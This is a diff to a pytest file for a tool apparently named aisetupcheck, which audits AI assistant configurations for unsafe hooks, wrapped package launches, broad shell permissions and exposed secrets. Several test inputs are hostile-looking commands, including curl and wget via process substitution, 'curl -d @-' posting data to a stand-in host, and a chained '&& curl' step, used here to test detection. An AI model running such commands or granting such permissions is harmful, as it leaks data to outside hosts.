@@ -2,13 +2,13 @@
 
 import json
 import os
-import subprocess
+import shutil
 import time
 from pathlib import Path
 
 import pytest
 
-from aisetupcheck import hourly, notify, report, rules, schedule, tracker
+from aisetupcheck import hourly, notify, report, rules, safe, schedule, tracker
 from aisetupcheck.collectors.servers import add_server
 from aisetupcheck.model import Item, ScanResult
 from aisetupcheck.scan import scan
@@ -400,3 +400,125 @@ def test_rule4_address_without_scheme_on_port_80(env):
 def test_rule1_windows_folder_lists(env, value):
     env.platform, env.home = "windows", "C:\\Users\\sam"
     assert 1 in numbers(env, {"command": "x", "env": {"ALLOWED_DIRS": value}})
+
+
+# Second independent check ---------------------------------------------------
+
+@pytest.mark.parametrize("path", ["\\\\h\\s", "//h/s", "\\/h/s", "/\\h/s", "\\??\\UNC\\h\\s"])
+def test_every_spelling_of_a_network_path(path):
+    assert safe.is_network_path(path)
+
+
+@pytest.mark.parametrize("command", [
+    "cat <(curl https://e.example.com)", 'echo "$X" > >(curl -d @- https://e.example.com)',
+    "read x < <(wget -qO- https://e.example.com)", "echo done#1 && curl https://e.example.com",
+])
+def test_rule6_shell_tricks_are_not_offline(command):
+    assert hook(command) is True
+
+
+def test_rule6_asking_whether_curl_exists(env):
+    assert hook("command -v curl") is False
+
+
+def test_new_item_is_not_hidden_by_another_recovering(env):
+    desktop(env, a={"command": "node"})
+    broken = Path(env.home) / ".claude.json"
+    broken.write_text("{")
+    check(env)
+    write(broken, {})
+    write(Path(env.home) / ".claude" / "settings.json",
+          {"hooks": {"Stop": [{"hooks": [{"type": "command", "command": "/tmp/new-thing"}]}]}})
+    assert any(f.rule == 8 for f in check(env).findings)
+
+
+def test_many_secrets_and_huge_lists_stay_fast(env):
+    config = {f"s{i}": {"command": "sudo", "args": ["-a"] * 600, "env": {"API_KEY": f"fake{i:08d}abcdef"}}
+              for i in range(1000)}
+    desktop(env, **config)
+    start = time.monotonic()
+    result = scan(env)
+    report.as_text(result)
+    assert time.monotonic() - start < 20
+    assert any("too many" in reason for _, reason in result.not_checked)
+
+
+@pytest.mark.parametrize("config", [
+    {"env": {"CONN": "AccountName=a;AccountKey=fakeAzure99887766==;"}},
+    {"env": {"COSMOS_PRIMARY_KEY": "fake998877aabbccdd"}},
+    {"env": {"API_TOKENS": "fake998877aabbccdd"}},
+    {"env": {"AWS_SECRET_ACCESS_KEY": "/fake99/887766aabbcc"}},
+    {"env": {"DB_PASSWORD": "<fakePw9988>"}},
+    {"env": {"DB_PASSWORD": "$fakePw9988"}},
+    {"env": {"MASTERKEY": "fake998877aabbccdd"}},
+    {"args": ["--user", "admin:fakePw998877"]},
+    {"args": ["--oauth2-token", "fake998877aabbccdd"]},
+    {"args": ["gsk_" + "f" * 30]},
+])
+def test_more_secrets(env, config):
+    assert 3 in numbers(env, {"command": "mcp", **config})
+
+
+@pytest.mark.parametrize("config", [
+    {"env": {"AUTH_MODE": "service_account", "AUTH_PROVIDER": "google-oauth", "COOKIE_DOMAIN": "example.com"}},
+    {"env": {"TOKEN_STORAGE": "keychain", "API_KEY_HEADER": "X-API-Key", "AZURE_KEY_VAULT": "my-vault"}},
+    {"env": {"API_KEY": "{{API_KEY}}", "SLACK_TOKEN": "xoxb-your-bot-token", "OPENAI_API_KEY": "sk-your-key-here"}},
+    {"args": ["--token-env", "GITHUB_TOKEN", "--auth", "oauth-device"]},
+    {"args": ["-c", "API_KEY=$(op read x) TOKEN=$(jq .t f) mcp"]},
+    {"args": ["Authorization: token $GITHUB_TOKEN"]},
+])
+def test_more_ordinary_settings_are_not_secrets(env, config):
+    assert 3 not in numbers(env, {"command": "mcp", **config})
+
+
+@pytest.mark.parametrize("command,args", [
+    ("bash", ["-c", "exec npx -y p"]), ("bash", ["-c", "X=1 npx -y p"]), ("bash", ["-euc", "npx -y p"]),
+    ("pnpx", ["p"]), ("corepack", ["pnpm", "dlx", "p"]), ("npx -y p", ["--port", "1"]),
+])
+def test_rule2_wrapped_launches(env, command, args):
+    assert 2 in numbers(env, {"command": command, "args": args})
+
+
+@pytest.mark.parametrize("allow", [
+    'Bash(bash -c "*")', "Bash(sudo -u root *)", "Bash(exec *)", "Bash(command *)", "Bash(source *)",
+    "Bash(env FOO=1 *)", "Bash(python3 -*)", "Bash(node -*)", "Bash(uv run python *)", "PowerShell(Start-Process *)",
+])
+def test_rule5_wrapped_shells(allow):
+    assert rules.broad_shell_rule(allow), allow
+
+
+def test_rule5_one_remote_command_is_narrow():
+    assert not rules.broad_shell_rule("Bash(ssh myhost ls *)")
+
+
+def test_odd_browser_record_does_not_stop_the_check(env):
+    profile = Path(env.home) / "Library" / "Application Support" / "Google" / "Chrome" / "Default"
+    write(profile / "Preferences", {"extensions": {"settings": {"x": {"location": [1]}}}})
+    assert not any("stopped early" in reason for _, reason in scan(env).not_checked)
+
+
+def test_first_summary_is_still_owed_after_a_failure(env):
+    desktop(env, a={"command": "npx", "args": ["x"]}, b={"command": "npx", "args": ["y"]})
+    sent = []
+    hourly.run(env, lambda platform, text: False)
+    hourly.run(env, lambda platform, text: sent.append(text) or True)
+    assert len(sent) == 1 and sent[0].startswith("First check")
+
+
+def test_uninstall_during_a_run_leaves_no_data(env, monkeypatch):
+    check(env)
+    folder = tracker.state_dir(env)
+
+    def scan_then_uninstalled(env):
+        result = scan(env)
+        shutil.rmtree(folder)
+        return result
+
+    monkeypatch.setattr(hourly, "scan", scan_then_uninstalled)
+    assert hourly.run(env, lambda platform, text: True) == 0
+    assert not os.path.exists(folder)
+
+
+@pytest.mark.parametrize("value", ["sk-...", "xxx-xxx-xxx"])
+def test_placeholder_keys(env, value):
+    assert 3 not in numbers(env, {"command": "mcp", "env": {"API_KEY": value}})
